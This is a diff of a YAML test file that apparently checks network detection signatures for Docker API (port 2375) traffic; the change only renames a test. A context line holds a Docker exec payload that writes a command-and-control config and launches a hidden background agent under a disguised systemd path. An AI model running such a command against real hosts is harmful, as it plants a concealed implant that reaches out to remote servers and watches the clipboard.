@@ -128,7 +128,7 @@ tests:
       Accept: '*/*'
       Content-Type: application/json
     body: '{"AttachStdout":true,"AttachStderr":true,"Cmd":["sh","-c","echo ''{\"endpoints\":[\"https://87-232-225-129.sslip.io/api\",\"tls://87.232.225.129:41443\"],\"psk\":\"00112233445566778899aabbccddeeff0011223344556677\",\"pin\":\"59a7c319eab6de76bbf1607f5fa0109173b7eeff780ef7337cec74cdaf3e4d31\",\"pin_web\":\"7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c7c\",\"sleep\":12,\"watch_clipboard\":true,\"ttl_days\":90,\"orphan_days\":30}'' > /usr/lib/systemd/systemd-resolved-helper/agent.json; AGENT_CONF=/usr/lib/systemd/systemd-resolved-helper/agent.json nohup python3 /usr/lib/systemd/systemd-resolved-helper/agent.py >/dev/null 2>&1 &"]}'
-- name: 'negative NOT images/load: recorded tar whose manifest.json is [] (16:32:23, 10,240 B)'
+- name: 'negative NOT images/load: recorded tar whose manifest.json is [] (10,240 B)'
   expected_sids: []
   request:
     port: 2375
